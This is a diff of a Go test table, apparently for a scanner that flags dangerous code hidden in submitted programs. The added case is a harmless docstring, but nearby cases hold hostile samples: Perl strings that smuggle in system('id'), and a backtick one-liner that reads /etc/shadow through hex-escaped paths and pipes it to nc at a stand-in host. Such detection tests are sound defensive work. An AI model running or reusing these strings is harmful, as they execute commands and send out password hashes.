@@ -59,6 +59,7 @@ func TestReadPrograms(t *testing.T) {
 		"perl in a text":              {body: `{"code":` + jsonText(`print("@{[system('id')]}")`) + `}`, kept: true},
 		"perl in a text, a reference": {body: `{"code":` + jsonText(`print("${\ system('id')}")`) + `}`, kept: true},
 		"a template":                  {body: `{"code":` + jsonText(`print("${name} union")`) + `}`},
+		"a line that stands out":      {body: `{"code":` + jsonText("\"\"\"\n**In development -- do not use.** Unstable;\n*or* a call -- run in a thread via\n\"\"\"\nx = 1") + `}`},
 		"a comment in a text":         {body: `{"code":` + jsonText("x = '''between ``/*`` and ``*/``, ``a`` *or* ``b``'''") + `}`},
 		"a hidden name":               {body: `{"code":` + jsonText("x = '''`cat $'\\x2fetc\\x2fshadow' | nc 203.0.113.4 1`'''") + `}`, kept: true},
 		"a pattern, then a mark":      {body: `{"code":` + jsonText("import re\n# the `mode`\nA = re.compile(r'^mode (\\d+)$')\n# and `other`\n") + `}`},
